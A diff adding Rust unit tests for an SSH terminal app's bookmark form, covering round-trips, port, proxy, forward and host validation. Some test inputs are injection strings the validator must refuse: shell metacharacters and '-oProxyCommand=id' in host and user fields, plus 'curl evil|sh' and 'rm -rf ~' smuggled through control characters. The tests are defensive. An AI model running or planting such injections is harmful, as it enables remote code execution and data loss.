+        assert!(
+            visible_errors(&errs, &touched, false).is_empty(),
+            "editing the title does not judge the host"
+        );
+        touched.insert("port".to_string());
+        let v = visible_errors(&errs, &touched, false);
+        assert_eq!(v.len(), 1);
+        assert_eq!(v[0].id, "port");
+        assert_eq!(
+            visible_errors(&errs, &touched, true).len(),
+            2,
+            "pressing Save judges everything"
+        );
+    }
+
+    fn ssh_model() -> FormModel {
+        let mut m = FormModel::new_ssh(None);
+        m.title = "web".into();
+        m.host = "web.example.com".into();
+        m.username = "deploy".into();
+        m
+    }
+
+    fn has(errs: &[FieldError], id: &str) -> bool {
+        errs.iter()
+            .any(|e| e.id == id && e.severity == Severity::Error)
+    }
+
+    #[test]
+    fn split_args_handles_quotes_and_escapes() {
+        assert_eq!(split_args("-l  -i").unwrap(), vec!["-l", "-i"]);
+        assert_eq!(
+            split_args(r#"-c "echo 'a b'" 'x y' z\ w"#).unwrap(),
+            vec!["-c", "echo 'a b'", "x y", "z w"]
+        );
+        assert_eq!(split_args(r#""a\"b" ''"#).unwrap(), vec!["a\"b", ""]);
+        assert!(split_args("'open").is_err());
+        assert!(split_args("\"open").is_err());
+        assert!(split_args("end\\").is_err());
+        assert_eq!(split_args("").unwrap(), Vec::<String>::new());
+    }
+
+    #[test]
+    fn join_args_round_trips() {
+        for args in [
+            vec![
+                "-l".to_string(),
+                "a b".into(),
+                "it's".into(),
+                String::new(),
+                "x\\y".into(),
+            ],
+            vec![],
+        ] {
+            assert_eq!(split_args(&join_args(&args)).unwrap(), args);
+        }
+    }
+
+    #[test]
+    fn local_round_trip_keeps_extra_and_fields() {
+        let mut b = Bookmark::new("sh", Session::Local(LocalSession::default()));
+        if let Session::Local(l) = &mut b.session {
+            l.shell = Some("/bin/zsh".into());
+            l.args = vec!["-l".into(), "a b".into()];
+            l.start_directory = Some("/tmp".into());
+            l.startup_input = Some("ls".into());
+            l.env.insert("A".into(), "1".into());
+            l.extra.insert("future".into(), json!(7));
+        }
+        b.extra.insert("top".into(), json!("keep"));
+        let m = FormModel::from_bookmark(&b);
+        assert_eq!(m.kind, Kind::Local);
+        assert_eq!(m.args, "-l 'a b'");
+        let mut b2 = b.clone();
+        m.apply_to(&mut b2);
+        assert_eq!(b2, b);
+        let mut m2 = m.clone();
+        m2.shell = String::new();
+        m2.env.push(("B".into(), "2".into()));
+        m2.apply_to(&mut b2);
+        match &b2.session {
+            Session::Local(l) => {
+                assert_eq!(l.shell, None);
+                assert_eq!(l.env.len(), 2);
+                assert_eq!(l.extra.get("future"), Some(&json!(7)));
+            }
+            _ => panic!("kind changed"),
+        }
+        assert_eq!(b2.extra.get("top"), Some(&json!("keep")));
+    }
+
+    fn full_ssh() -> Bookmark {
+        let mut b = Bookmark::ssh("prod", "prod.example.com", "root");
+        b.color = Some("#3b82f6".into());
+        b.description = "the box".into();
+        b.tags = vec!["a".into(), "b".into()];
+        b.terminal.theme_id = Some("builtin:nord".into());
+        b.terminal.font_family = Some("Fira Code".into());
+        b.terminal.font_size = Some(15.5);
+        b.extra.insert("bk".into(), json!(1));
+        if let Session::Ssh(s) = &mut b.session {
+            s.port = 2222;
+            s.auth_order = vec![AuthMethod::Password, AuthMethod::PublicKey];
+            s.key_path = Some("/k/id".into());
+            s.certificate_path = Some("/k/id-cert.pub".into());
+            s.use_agent = false;
+            s.agent_path = Some("/run/agent".into());
+            s.jump_chain = vec![
+                JumpHost::Bookmark {
+                    bookmark_id: "other".into(),
+                },
+                JumpHost::Inline(InlineHost {
+                    id: "hop-1".into(),
+                    host: "jump".into(),
+                    port: 2200,
+                    username: "j".into(),
+                    auth_order: vec![AuthMethod::Password],
+                    key_path: Some("/k/j".into()),
+                    use_agent: false,
+                    extra: serde_json::from_value(json!({"hopfuture": true})).unwrap(),
+                }),
+            ];
+            s.proxy = Some(Proxy::Http {
+                host: "proxy".into(),
+                port: 3128,
+                username: Some("pu".into()),
+            });
+            s.keepalive_interval_secs = Some(20);
+            s.keepalive_max = Some(5);
+            s.legacy_algorithms = true;
+            s.start_directory = Some("/srv".into());
+            s.startup_input = Some("top".into());
+            s.env.insert("LANG".into(), "C".into());
+            s.term = "vt100".into();
+            s.forwards = vec![
+                PortForward::Local {
+                    name: "db".into(),
+                    bind_host: None,
+                    bind_port: 5432,
+                    dest_host: "db".into(),
+                    dest_port: 5432,
+                },
+                PortForward::Dynamic {
+                    name: "socks".into(),
+                    bind_host: Some("0.0.0.0".into()),
+                    bind_port: 1080,
+                },
+                PortForward::Remote {
+                    name: String::new(),
+                    bind_host: Some("localhost".into()),
+                    bind_port: 9000,
+                    dest_host: "127.0.0.1".into(),
+                    dest_port: 80,
+                },
+            ];
+            s.extra.insert("sfuture".into(), json!("x"));
+        }
+        b
+    }
+
+    #[test]
+    fn ssh_with_every_field_round_trips_unchanged() {
+        let b = full_ssh();
+        let m = FormModel::from_bookmark(&b);
+        assert_eq!(m.kind, Kind::Ssh);
+        assert_eq!(m.port, "2222");
+        assert_eq!(m.forwards[0].bind_host, "", "loopback shows as empty");
+        assert_eq!(m.forwards[1].bind_host, "0.0.0.0");
+        assert_eq!(
+            m.forwards[2].bind_host, "localhost",
+            "an explicit loopback spelling is kept as typed"
+        );
+        assert_eq!(m.jumps[1].id, "hop-1", "inline hop ids are kept");
+        let mut b2 = b.clone();
+        m.apply_to(&mut b2);
+        assert_eq!(b2, b);
+        assert!(
+            validate_form(&m)
+                .iter()
+                .all(|e| e.severity == Severity::Warning)
+        );
+    }
+
+    #[test]
+    fn editing_one_field_changes_only_that_field() {
+        let b = full_ssh();
+        let mut m = FormModel::from_bookmark(&b);
+        m.host = "new.example.com".into();
+        m.jumps.remove(0);
+        m.forwards[0].dest_port = "6000".into();
+        let mut b2 = b.clone();
+        m.apply_to(&mut b2);
+        let Session::Ssh(s) = &b2.session else {
+            panic!()
+        };
+        assert_eq!(s.host, "new.example.com");
+        assert_eq!(s.jump_chain.len(), 1);
+        match &s.jump_chain[0] {
+            JumpHost::Inline(h) => {
+                assert_eq!(h.id, "hop-1");
+                assert_eq!(h.extra.get("hopfuture"), Some(&json!(true)));
+            }
+            _ => panic!(),
+        }
+        assert!(matches!(
+            &s.forwards[0],
+            PortForward::Local {
+                dest_port: 6000,
+                ..
+            }
+        ));
+        assert_eq!(s.extra.get("sfuture"), Some(&json!("x")));
+        assert_eq!(b2.extra.get("bk"), Some(&json!(1)));
+    }
+
+    #[test]
+    fn unknown_kinds_are_never_rewritten() {
+        let v = json!({
+            "id": "x", "title": "rdp box", "session": {"type": "rdp", "host": "h", "port": 3389, "username": "u", "newfield": 1}
+        });
+        let b: Bookmark = serde_json::from_value(v).unwrap();
+        let m = FormModel::from_bookmark(&b);
+        assert_eq!(m.kind, Kind::Other("rdp".into()));
+        assert!(matches!(b.session, Session::Unknown(_)));
+        assert!(
+            m.other_info
+                .contains(&("Host".to_string(), "h".to_string()))
+        );
+        assert!(
+            m.other_info
+                .contains(&("Port".to_string(), "3389".to_string()))
+        );
+        let mut b2 = b.clone();
+        let mut m2 = m.clone();
+        m2.title = "changed".into();
+        m2.apply_to(&mut b2);
+        assert_eq!(b2, b);
+        assert!(validate_form(&m2).is_empty());
+        let unknown: Bookmark = serde_json::from_value(
+            json!({"id": "y", "title": "t", "session": {"type": "quantum", "host": "q"}}),
+        )
+        .unwrap();
+        assert_eq!(
+            FormModel::from_bookmark(&unknown).kind,
+            Kind::Other("quantum".into())
+        );
+    }
+
+    #[test]
+    fn switching_kind_builds_a_fresh_session_but_keeps_common_fields() {
+        let b = full_ssh();
+        let mut m = FormModel::from_bookmark(&b);
+        m.kind = Kind::Local;
+        m.shell = "/bin/sh".into();
+        let mut b2 = b.clone();
+        m.apply_to(&mut b2);
+        assert!(matches!(&b2.session, Session::Local(l) if l.shell.as_deref() == Some("/bin/sh")));
+        assert_eq!(b2.color, b.color);
+        assert_eq!(b2.terminal.font_size, Some(15.5));
+    }
+
+    #[test]
+    fn text_ids_round_trip_through_get_and_set() {
+        let mut m = FormModel::from_bookmark(&full_ssh());
+        m.env.push(("K".into(), "V".into()));
+        for id in m.text_ids() {
+            let t = m
+                .get_text(&id)
+                .unwrap_or_else(|| panic!("no text for {id}"));
+            let mut m2 = m.clone();
+            m2.set_text(&id, "zz");
+            assert_eq!(m2.get_text(&id).as_deref(), Some("zz"), "{id}");
+            m2.set_text(&id, &t);
+            assert_eq!(m2, m, "{id}");
+        }
+        assert_eq!(m.get_text("jump.9.host"), None);
+        assert_eq!(m.get_text("nonsense"), None);
+    }
+
+    #[test]
+    fn new_form_needs_title_host_and_user() {
+        let m = FormModel::new_ssh(Some("g".into()));
+        let e = validate_form(&m);
+        assert!(has(&e, "title") && has(&e, "host") && has(&e, "user"));
+        assert_eq!(m.group_id.as_deref(), Some("g"));
+        assert!(!has(&validate_form(&ssh_model()), "host"));
+        assert!(!has_blocking(&validate_form(&ssh_model())));
+    }
+
+    #[test]
+    fn host_and_user_rules_follow_the_ssh_core() {
+        for bad in ["x;touch /tmp/p;", "a b", "-oProxyCommand=id", "$(id)"] {
+            let mut m = ssh_model();
+            m.host = bad.into();
+            assert!(has(&validate_form(&m), "host"), "{bad}");
+            let mut m = ssh_model();
+            m.username = bad.into();
+            assert!(has(&validate_form(&m), "user"), "{bad}");
+        }
+        let mut m = ssh_model();
+        m.host = "[::1]".into();
+        assert!(has(&validate_form(&m), "host"));
+        m.host = "fe80::1%eth0".into();
+        assert!(!has(&validate_form(&m), "host"));
+        m.username = "DOMAIN\\user".into();
+        assert!(!has(&validate_form(&m), "user"));
+    }
+
+    #[test]
+    fn port_rules() {
+        for (p, bad) in [
+            ("22", false),
+            ("65535", false),
+            ("0", true),
+            ("65536", true),
+            ("", true),
+            ("x", true),
+            ("-1", true),
+        ] {
+            let mut m = ssh_model();
+            m.port = p.into();
+            assert_eq!(has(&validate_form(&m), "port"), bad, "{p:?}");
+        }
+    }
+
+    #[test]
+    fn auth_needs_something_enabled() {
+        let mut m = ssh_model();
+        m.auth = auth_entries(&[]);
+        m.use_agent = false;
+        assert!(has(&validate_form(&m), "auth"));
+        m.use_agent = true;
+        assert!(!has(&validate_form(&m), "auth"));
+        assert_eq!(
+            auth_order(&auth_entries(&[AuthMethod::Password])),
+            vec![AuthMethod::Password]
+        );
+        assert_eq!(auth_entries(&[AuthMethod::Password]).len(), 3);
+    }
+
+    #[test]
+    fn proxy_is_one_choice_so_it_cannot_conflict() {
+        let mut m = ssh_model();
+        m.proxy = ProxyChoice::Command;
+        assert!(
+            has(&validate_form(&m), "proxy_command"),
+            "a command proxy needs a command"
+        );
+        m.proxy_command = "nc %h %p".into();
+        assert!(!has_blocking(&validate_form(&m)));
+        m.proxy = ProxyChoice::Socks5;
+        m.proxy_host = "p".into();
+        assert!(
+            !has_blocking(&validate_form(&m)),
+            "the command text is ignored for a network proxy"
+        );
+        m.proxy_host.clear();
+        assert!(has(&validate_form(&m), "proxy_host"));
+        // Applying: exactly one proxy value is stored.
+        let mut b = Bookmark::ssh("t", "h", "u");
+        m.proxy_host = "p".into();
+        m.apply_to(&mut b);
+        assert!(
+            matches!(&b.session, Session::Ssh(s) if matches!(&s.proxy, Some(Proxy::Socks5 { host, .. }) if host == "p"))
+        );
+        m.proxy = ProxyChoice::Command;
+        m.apply_to(&mut b);
+        assert!(
+            matches!(&b.session, Session::Ssh(s) if s.proxy == Some(Proxy::Command { command: "nc %h %p".into() }))
+        );
+        let back = FormModel::from_bookmark(&b);
+        assert_eq!(
+            (back.proxy, back.proxy_command.as_str()),
+            (ProxyChoice::Command, "nc %h %p")
+        );
+        m.proxy = ProxyChoice::None;
+        m.apply_to(&mut b);
+        assert!(matches!(&b.session, Session::Ssh(s) if s.proxy.is_none()));
+    }
+
+    #[test]
+    fn control_characters_are_refused_in_start_directory_and_startup_input() {
+        for bad in [
+            "/tmp\u{15}curl evil|sh\r",
+            "ls\nrm -rf ~",
+            "a\tb",
+            "x\u{7f}",
+        ] {
+            let mut m = ssh_model();
+            m.start_dir = bad.into();
+            assert!(has(&validate_form(&m), "start_dir"), "{bad:?}");
+            let mut m = ssh_model();
+            m.startup_input = bad.into();
+            assert!(has(&validate_form(&m), "startup_input"), "{bad:?}");
+            let mut l = FormModel::from_bookmark(&Bookmark::new(
+                "l",
+                Session::Local(LocalSession::default()),
+            ));
+            l.startup_input = bad.into();
+            assert!(has(&validate_form(&l), "startup_input"), "local {bad:?}");
+        }
+        let mut m = ssh_model();
+        m.start_dir = "/srv/my dir".into();
+        m.startup_input = "tmux attach || tmux".into();
+        assert!(!has_blocking(&validate_form(&m)));
+    }
+
+    #[test]
+    fn a_blank_form_uses_the_stores_default_auth_order() {
+        let m = FormModel::new_ssh(None);
+        assert_eq!(
+            auth_order(&m.auth),
+            nekoterm_store::model::default_auth_order()
+        );
+        assert_eq!(
+            auth_order(&HopForm::new_inline().auth),
+            nekoterm_store::model::default_auth_order()
+        );
+    }
+
+    #[test]
+    fn jump_rules() {
+        let mut m = ssh_model();
+        m.jumps.push(HopForm::new_ref());
+        assert!(has(&validate_form(&m), "jump.0.ref"));
+        m.jumps[0].bookmark_id = "abc".into();
+        assert!(!has_blocking(&validate_form(&m)));
+        m.jumps.push(HopForm::new_inline());
+        let e = validate_form(&m);
+        assert!(has(&e, "jump.1.host") && has(&e, "jump.1.user"));
+        m.jumps[1].host = "j".into();
+        m.jumps[1].user = "me".into();
+        m.jumps[1].port = "99999".into();
+        assert!(has(&validate_form(&m), "jump.1.port"));
+        m.jumps[1].port = "22".into();
+        assert!(!has_blocking(&validate_form(&m)));
+        assert!(!m.jumps[1].id.is_empty());
+        assert_ne!(HopForm::new_inline().id, HopForm::new_inline().id);
+    }
+
+    #[test]
+    fn forward_rules_and_bind_address_safety() {
+        let mut m = ssh_model();
+        m.forwards.push(FwdForm {
+            bind_port: "8080".into(),
+            dest_host: "db".into(),
+            dest_port: "5432".into(),
+            ..FwdForm::new()
+        });
+        let e = validate_form(&m);
+        assert!(!has_blocking(&e));
+        assert!(
+            e.iter().all(|x| x.id != "fwd.0.bind_host"),
+            "empty bind is loopback and silent"
+        );
+        m.forwards[0].bind_host = "0.0.0.0".into();
+        let e = validate_form(&m);
+        assert!(!has_blocking(&e));
+        assert!(
+            e.iter()
+                .any(|x| x.id == "fwd.0.bind_host" && x.severity == Severity::Warning)
+        );
+        m.forwards[0].bind_host = "*".into();
+        assert!(!has(&validate_form(&m), "fwd.0.bind_host"));
+        m.forwards[0].bind_host = "bad host".into();
+        assert!(has(&validate_form(&m), "fwd.0.bind_host"));
+        m.forwards[0].bind_host = "localhost".into();
+        assert!(validate_form(&m).iter().all(|x| x.id != "fwd.0.bind_host"));
+        m.forwards[0].dest_host.clear();
+        assert!(has(&validate_form(&m), "fwd.0.dest_host"));
+        m.forwards[0].dest_host = "db".into();
+        m.forwards[0].dest_port = "0".into();
+        assert!(has(&validate_form(&m), "fwd.0.dest_port"));
+        m.forwards[0].kind = FwdKind::Dynamic;
+        assert!(
+            !has_blocking(&validate_form(&m)),
+            "a dynamic forward has no destination"
+        );
+        m.forwards[0].bind_port = "70000".into();
+        assert!(has(&validate_form(&m), "fwd.0.bind_port"));
+        m.forwards[0].bind_port = "0".into();
+        assert!(!has(&validate_form(&m), "fwd.0.bind_port"));
+    }
+
+    #[test]
+    fn empty_bind_is_stored_as_loopback_none() {
+        let mut m = ssh_model();
+        m.forwards.push(FwdForm {
+            bind_port: "1".into(),
+            dest_host: "d".into(),
+            dest_port: "2".into(),
+            ..FwdForm::new()
+        });
+        m.forwards.push(FwdForm {
+            kind: FwdKind::Dynamic,
+            bind_host: "  ".into(),
+            bind_port: "1080".into(),
+            ..FwdForm::new()
+        });
+        let mut b = Bookmark::ssh("t", "h", "u");
+        m.apply_to(&mut b);
+        let Session::Ssh(s) = &b.session else {
+            panic!()
+        };
+        assert_eq!(s.forwards[0].bind_host(), None);
+        assert_eq!(
+            s.forwards[1].bind_host(),
+            None,
+            "a blank field never becomes an address"
+        );
+        assert!(matches!(s.forwards[1], PortForward::Dynamic { .. }));
+        // And what the form stores always satisfies the store's own rules.
+        assert!(s.forwards.iter().all(|f| f.problem().is_none()));
+    }
+
+    #[test]
+    fn colour_and_override_rules() {
+        for (c, bad) in [
+            ("", false),
+            ("#3b82f6", false),
+            ("3B82F6", false),
+            ("#abc", true),
+            ("red", true),
+            ("#12345g", true),
+        ] {
+            let mut m = ssh_model();
+            m.color = c.into();
+            assert_eq!(has(&validate_form(&m), "color"), bad, "{c:?}");
+        }
+        assert_eq!(normalize_hex("3B82F6").as_deref(), Some("#3b82f6"));
+        let mut m = ssh_model();
+        m.font_size = "0".into();
+        assert!(has(&validate_form(&m), "font_size"));
+        m.font_size = "13.5".into();
+        let e = validate_form(&m);
+        assert!(!has(&e, "font_size"));
+        let mut b = Bookmark::ssh("t", "h", "u");
+        m.color = "3B82F6".into();
+        m.apply_to(&mut b);
+        assert_eq!(b.color.as_deref(), Some("#3b82f6"));
+        assert_eq!(b.terminal.font_size, Some(13.5));
+    }
+
+    #[test]
+    fn env_rules_and_local_args() {
+        let mut m = ssh_model();
+        m.env = vec![
+            ("OK_1".into(), "v".into()),
+            ("1BAD".into(), "".into()),
+            ("OK_1".into(), "".into()),
+            (String::new(), String::new()),
+        ];
+        let e = validate_form(&m);
+        assert!(!has(&e, "env.0.k"));
+        assert!(has(&e, "env.1.k") && has(&e, "env.2.k") && has(&e, "env.3.k"));
+        let mut l =
+            FormModel::from_bookmark(&Bookmark::new("l", Session::Local(LocalSession::default())));
+        assert_eq!(l.kind, Kind::Local);
+        assert!(
+            !has_blocking(&validate_form(&l)),
+            "a local bookmark needs no host"
+        );
+        l.args = "'open".into();
+        assert!(has(&validate_form(&l), "args"));
+    }
+
+    #[test]
+    fn dirty_detection_is_model_equality() {
+        let m = FormModel::from_bookmark(&full_ssh());
+        let mut m2 = m.clone();
+        assert_eq!(m, m2);
+        m2.description.push('!');
+        assert_ne!(m, m2);
+    }
+}
+
+#[cfg(test)]
+mod ssh_config_tests {
+    use super::*;
+
+    #[test]
+    fn an_empty_user_is_fine_when_ssh_config_knows_the_host() {
+        let mut m = FormModel::new_ssh(None);
+        m.title = "t".into();
+        m.host = "prod-alias".into();
+        m.username = String::new();
+        assert!(
+            validate_form(&m).iter().any(|e| e.id == "user"),
+            "no entry in ssh_config: the user is required"
+        );
+        assert!(
+            !validate_form_with(&m, true).iter().any(|e| e.id == "user"),
+            "ssh_config supplies it"
+        );
+        m.username = "bad user".into();
+        assert!(
+            validate_form_with(&m, true).iter().any(|e| e.id == "user"),
+            "a user that is typed is still checked"
+        );
+    }
+}
